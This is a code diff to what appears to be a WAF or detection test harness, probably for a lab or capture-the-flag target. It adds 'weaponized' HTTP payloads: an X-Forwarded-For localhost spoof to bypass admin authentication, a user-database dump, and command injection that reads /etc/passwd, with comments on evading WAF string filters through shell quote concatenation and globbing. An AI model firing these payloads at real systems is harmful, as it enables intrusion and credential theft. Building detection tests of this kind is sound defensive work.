@@ -317,6 +317,49 @@ WEAPONIZED: dict[str, list[dict]] = {
             "needle": "passwd",
             "class": "dir-list",
         },
+        {
+            "name": "admin-xff-auth-bypass-flag",
+            "path": "/admin/index.php",
+            "param": "_",
+            "payload": "1",
+            "headers": {"X-Forwarded-For": "127.0.0.1"},
+            "needle": "FLAG",
+            "class": "auth-bypass + flag",
+        },
+        {
+            "name": "admin-xff-user-db-dump",
+            "path": "/admin/index.php",
+            "param": "_",
+            "payload": "1",
+            "headers": {"X-Forwarded-For": "127.0.0.1"},
+            "needle": "User Database",
+            "class": "auth-bypass + creds",
+        },
+        {
+            "name": "admin-cmd-shell-concat-cat-passwd",
+            "path": "/admin/index.php",
+            "param": "cmd",
+            # WAF blocks the literal 'etc/passwd' substring, but shell
+            # string concat '/et'"c/"passwd resolves to /etc/passwd at
+            # argv expansion. The WAF never sees the final joined form.
+            "payload": "cat /et'c/'passwd",
+            "headers": {"X-Forwarded-For": "127.0.0.1"},
+            "needle": "root:x:0:0",
+            "class": "auth-bypass + RCE",
+        },
+        {
+            "name": "admin-cmd-glob-cat-passwd",
+            "path": "/admin/index.php",
+            "param": "cmd",
+            # Shell glob '/et*/passwd' expands to /etc/passwd at runtime.
+            # The glob form has no 'etc/passwd' substring for the WAF to
+            # catch. Same bypass class as the engine.signature_families
+            # 'glob' rules — symmetric test.
+            "payload": "cat /et*/passwd",
+            "headers": {"X-Forwarded-For": "127.0.0.1"},
+            "needle": "root:x:0:0",
+            "class": "auth-bypass + glob RCE",
+        },
     ],
     # Hardened WordPress — .htaccess blocks ^author=\d+ user enumeration.
     # The htaccess RewriteCond checks the raw query string, but WordPress
@@ -357,7 +400,9 @@ def fire_weaponized(target: str) -> list[dict]:
             url = target.rstrip("/") + e["path"] + "?" + urllib.parse.urlencode(
                 {e["param"]: e["payload"]}
             )
-        req = urllib.request.Request(url, headers={"User-Agent": UA})
+        headers = {"User-Agent": UA}
+        headers.update(e.get("headers", {}))
+        req = urllib.request.Request(url, headers=headers)
         t0 = time.time()
         status = 0
         body = ""
